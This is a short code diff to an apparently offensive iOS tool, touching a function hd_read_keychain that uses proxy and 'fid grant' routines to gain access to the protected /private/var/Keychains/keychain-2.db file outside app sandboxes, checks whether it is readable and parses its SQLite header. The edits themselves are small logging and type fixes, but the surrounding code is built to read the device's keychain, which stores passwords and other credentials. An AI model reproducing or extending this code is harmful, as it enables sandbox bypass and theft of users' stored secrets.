@@ -1287,21 +1287,21 @@ NSDictionary *hd_read_keychain(void) {
 
     // First, grant access to the Keychains directory
     if (!gProxy) hd_connect();
-    NSDictionary *grant = hd_photos_grant(@"/private/var/mobile/Media");
+    (void)hd_photos_grant(@"/private/var/mobile/Media");
     // Try fid route for /private/var/Keychains (outside mobile containers)
     NSDictionary *fidGrant = hd_fid_grant(kcPath);
-    HDLog(@"keychain fid grant: %@", fidGrant);
+    NSLog(@"keychain fid grant: %@", fidGrant);
 
     // Check if the file is accessible
     NSDictionary *st = hd_status(kcPath);
-    HDLog(@"keychain status: %@", st);
+    NSLog(@"keychain status: %@", st);
 
     if (![st[@"ok"] boolValue] && ![st[@"readable"] boolValue]) {
         // Try alternative path
         NSString *altPath = @"/var/Keychains/keychain-2.db";
         hd_fid_grant(altPath);
         st = hd_status(altPath);
-        HDLog(@"keychain alt status: %@", st);
+        NSLog(@"keychain alt status: %@", st);
         if ([st[@"ok"] boolValue] || [st[@"readable"] boolValue]) {
             kcPath = altPath;
         }
@@ -1335,7 +1335,7 @@ NSDictionary *hd_read_keychain(void) {
     BOOL isSQLite = (len >= 16 && memcmp(bytes, "SQLite format 3\000", 16) == 0);
 
     // Parse SQLite header fields
-    uint16_t pageSize = 0;
+    uint32_t pageSize = 0;
     uint32_t totalPages = 0;
     uint32_t schemaVersion = 0;
     if (isSQLite && len >= 100) {
